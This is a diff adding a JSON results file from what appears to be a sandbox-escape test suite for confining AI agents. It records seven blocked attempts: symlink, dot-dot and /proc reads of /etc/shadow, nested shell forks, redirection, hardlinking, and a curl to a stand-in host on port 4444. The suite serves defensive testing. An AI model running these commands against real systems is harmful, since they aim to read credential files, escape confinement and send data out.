@@ -1,0 +1,101 @@
+{
+  "timestamp": "2026-11-29T18:02:02Z",
+  "kernel_landlock_abi": 3,
+  "total_tests": 7,
+  "passed": 7,
+  "failed": 0,
+  "all_vectors_neutralized": true,
+  "tests": [
+    {
+      "id": "EV-01",
+      "name": "Symlink Traversal",
+      "technique": "Read symlink pointing outside allowed root to /etc/shadow",
+      "cmd": "cat /tmp/agentguard/project/leak_symlink",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 1,
+      "stderr_snippet": "cat: /tmp/agentguard/project/leak_symlink: Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    },
+    {
+      "id": "EV-02",
+      "name": "Path Traversal (..)",
+      "technique": "Relative dot-dot traversal escaping /tmp/agentguard/project",
+      "cmd": "cat /tmp/agentguard/project/../../../../etc/shadow",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 1,
+      "stderr_snippet": "cat: /tmp/agentguard/project/../../../../etc/shadow: Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    },
+    {
+      "id": "EV-03",
+      "name": "Procfs FD Reuse",
+      "technique": "Accessing host system files via /proc/1/root/etc/shadow",
+      "cmd": "cat /proc/1/root/etc/shadow",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 1,
+      "stderr_snippet": "cat: /proc/1/root/etc/shadow: Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    },
+    {
+      "id": "EV-04",
+      "name": "Grandchild Fork Escape",
+      "technique": "Deeply nested subshell fork attempting to escape Landlock inheritance",
+      "cmd": "bash -c bash -c 'bash -c \"cat /etc/shadow\"'",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 126,
+      "stderr_snippet": "[AgentGuard-Executor] Failed to execute 'bash': Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    },
+    {
+      "id": "EV-05",
+      "name": "Shell Redirection Bypass",
+      "technique": "Input redirection via shell syntax: cat < /etc/shadow",
+      "cmd": "bash -c cat < /etc/shadow",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 126,
+      "stderr_snippet": "[AgentGuard-Executor] Failed to execute 'bash': Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    },
+    {
+      "id": "EV-06",
+      "name": "Hardlink Creation Attack",
+      "technique": "Attempting hardlink creation of sensitive host file inside scratch directory",
+      "cmd": "ln /etc/issue /tmp/agentguard/output/evasion_hardlink",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 126,
+      "stderr_snippet": "[AgentGuard-Executor] Failed to execute 'ln': Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    },
+    {
+      "id": "EV-07",
+      "name": "Direct Socket Exfiltration",
+      "technique": "Outbound TCP connection to non-whitelisted remote port (port 4444)",
+      "cmd": "curl -sS --connect-timeout 2 http://198.51.100.4:4444/leak",
+      "expected_blocked": true,
+      "actual_blocked": true,
+      "passed": true,
+      "returncode": 126,
+      "stderr_snippet": "[AgentGuard-Executor] Failed to execute 'curl': Permission denied",
+      "landlock_denied": true,
+      "net_enforcer": "cgroup_bpf"
+    }
+  ]
+}
